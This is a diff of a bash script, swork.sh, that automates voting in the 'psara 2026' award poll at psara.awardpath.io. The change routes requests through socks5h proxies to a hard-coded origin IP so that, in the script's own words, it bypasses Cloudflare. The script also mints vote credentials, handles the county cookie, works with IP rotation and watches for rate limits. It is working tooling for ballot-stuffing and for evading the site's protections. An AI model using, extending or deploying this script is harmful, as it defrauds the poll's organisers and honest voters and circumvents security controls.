@@ -1,8 +1,9 @@
 #!/usr/bin/env bash
 # swork.sh — pure curl flow for psara 2026.
 # Flow: page load -> visit -> challenge -> credential -> vote
-# All requests go to the origin IP via --resolve, bypassing Cloudflare.
-# One vote per invocation. vote.sh handles parallelism and IP rotation.
+# All requests use --connect-to to route psara.awardpath.io to the origin IP
+# directly. Combined with socks5h:// proxies, this bypasses Cloudflare:
+# the proxy tunnels to the IP you name, no DNS at the exit.
 #
 # Exit codes:
 #   0  voted (201 from /vote)
@@ -10,13 +11,6 @@
 #   2  bad args
 #   3  rate-limited (429 from /vote)
 #   4  proxy rotated mid-flow (page IP != vote_pre IP)
-#
-# NOTE: --resolve is a *client-side* DNS override. When --proxy is also set,
-# many HTTP proxies ignore it and do their own DNS resolution. If the proxy
-# resolves psara.awardpath.io normally, it goes through Cloudflare, not the
-# origin. To force origin routing through a proxy, the proxy must support
-# destination routing (some providers do; most don't). See the warning printed
-# when --proxy is used.
 
 set -uo pipefail
 
@@ -28,15 +22,10 @@ CURL_CONNECT_TIMEOUT=20
 STEP_DELAY="${STEP_DELAY:-2}"
 ORIGIN_IP="${ORIGIN_IP:-66.96.83.3}"
 
-# /vote verification is slow when it succeeds (observed 77s); 240 gives headroom.
-# A rate-limited (429) response is fast (~1-2s) and does not need this budget.
 VOTE_TIMEOUT="${VOTE_TIMEOUT:-240}"
 VOTE_CONNECT_TIMEOUT="${VOTE_CONNECT_TIMEOUT:-30}"
-
-# IP trace budget: api.ipify.org through a proxy can be slow; 10s is the cap.
 IP_TRACE_TIMEOUT="${IP_TRACE_TIMEOUT:-10}"
 
-# When set to 1, skip the credential-binding validation (for debug only).
 SKIP_CRED_VALIDATION="${SKIP_CRED_VALIDATION:-0}"
 # ============================================================================
 
@@ -55,15 +44,6 @@ while [ $# -gt 0 ]; do
 done
 [ -n "$OUTDIR" ] || { echo "missing --outdir" >&2; exit 2; }
 [ -n "$COUNTY" ] || { echo "missing --county" >&2; exit 2; }
-
-# Warn loudly if both --proxy and --resolve are in play, because their
-# interaction is the single most confusing failure mode in this script.
-if [ -n "$PROXY" ]; then
-  echo "[warn] --proxy set: many HTTP proxies ignore --resolve and do their own" >&2
-  echo "[warn] DNS. If this proxy resolves psara.awardpath.io normally, traffic" >&2
-  echo "[warn] goes through Cloudflare, NOT to ORIGIN_IP=${ORIGIN_IP}." >&2
-  echo "[warn] To verify: curl -v --proxy '${PROXY}' https://psara.awardpath.io/ | grep 'Connected to'" >&2
-fi
 
 emit_progress() {
   [ -n "$PROGRESS_FILE" ] || return 0
@@ -93,8 +73,6 @@ mkdir -p "$OUTDIR"
 # ---------- helpers ----------
 uuidgen_() { cat /proc/sys/kernel/random/uuid 2>/dev/null || python3 -c "import uuid;print(uuid.uuid4())"; }
 
-# Parse "uuid.exp.sig" -> "uuid exp sig_len human_date"
-# Field 2 (timestamp) is treated as ms if 13+ digits, else seconds.
 cred_fields() {
   local c="$1" p1 p2 p3 human="?"
   IFS='.' read -r p1 p2 p3 <<< "$c"
@@ -119,9 +97,6 @@ log_cred() {
   } >> "$FAIL_LOG"
 }
 
-# Validate the minted credential. Returns 0 on success, 1 on failure.
-# FIX: read the 4th field (human date) into a throwaway var, and check
-# sig_len (3rd field) not "clen".
 validate_credential() {
   local cred="$1" expect_uuid="$2" cuuid cexp csig _human
   read -r cuuid cexp csig _human < <(cred_fields "$cred")
@@ -169,7 +144,7 @@ log_fail() {
     head -c 2000 "$body_file" 2>/dev/null
     echo ""
     echo "--- response headers ---"
-    grep -iE 'server:|cf-ray:|x-ratelimit|retry-after|proxy-|via:|x-cache:|content-type:' "$headers_file" 2>/dev/null | head -20
+    grep -iE 'server:|x-ratelimit|retry-after|proxy-|via:|x-cache:|content-type:|x-psara-vote-access:' "$headers_file" 2>/dev/null | head -20
     echo ""
     if [ -s "$CURL_ERR" ]; then
       echo "--- curl stderr ---"
@@ -179,7 +154,6 @@ log_fail() {
   } >> "$FAIL_LOG"
 }
 
-# IP trace: writes to IP_LOG, echoes to stderr, optionally sets $2 to the IP.
 trace_ip() {
   local step="$1" outvar="${2:-}" ip t0 t1 dur
   t0=$(now_ms)
@@ -207,7 +181,7 @@ COMMON=(
 CURL=(curl -sS --max-time "$CURL_MAX_TIME" --connect-timeout "$CURL_CONNECT_TIMEOUT"
       -b "$COOKIE_JAR" -c "$COOKIE_JAR"
       -D "$OUTDIR/last_headers.txt"
-      --resolve "psara.awardpath.io:443:${ORIGIN_IP}"
+      --connect-to "psara.awardpath.io:443:${ORIGIN_IP}:443"
       "${COMMON[@]}")
 [ -n "$PROXY" ] && CURL+=(--proxy "$PROXY")
 
@@ -319,13 +293,11 @@ emit_progress "cred" "done"
 # ============================================================
 pace; emit_progress "vote" "run"
 
-# Precondition: /vote requires the county cookie set in step 3.
 if ! have_county_cookie; then
   echo "[vote] no psara_county_verified in jar — failing fast" >&2
   die_step vote "nocookie" "no_county_cookie" "$CRED"
 fi
 
-# FLAW-1 fix: check for mid-flow proxy rotation BEFORE spending the vote.
 VOTE_PRE_IP=""
 trace_ip "vote_pre" VOTE_PRE_IP
 if [ -n "$PAGE_IP" ] && [ -n "$VOTE_PRE_IP" ] \
@@ -348,7 +320,6 @@ t1=$(now_ms); elapsed=$((t1 - t0))
 [ -z "$vote_status" ] && vote_status="000"
 VOTE_ID=$(jq -r '.id // empty' "$OUTDIR/vote.json" 2>/dev/null || true)
 
-# Post-vote IP trace (informational; the gate was vote_pre above).
 VOTE_IP=""
 trace_ip "vote" VOTE_IP
 printf '{"worker":"%s","step":"vote","exit_ip":"%s","vote_status":"%s","elapsed_ms":%d,"ts":%d}\n' \
@@ -376,7 +347,6 @@ case "$vote_status" in
     echo "--- vote 403 body ---" >&2; head -c 500 "$OUTDIR/vote.json" >&2 2>/dev/null || true; echo >&2
     die_step vote "$vote_status" "vote_forbidden" "$CRED" ;;
   000)
-    # curl never got a response. Usually TLS-level kill or timeout.
     echo "--- vote 000 (no HTTP response) ---" >&2
     head -5 "$CURL_ERR" >&2 2>/dev/null || true
     die_step vote "000" "vote_no_response" "$CRED" ;;
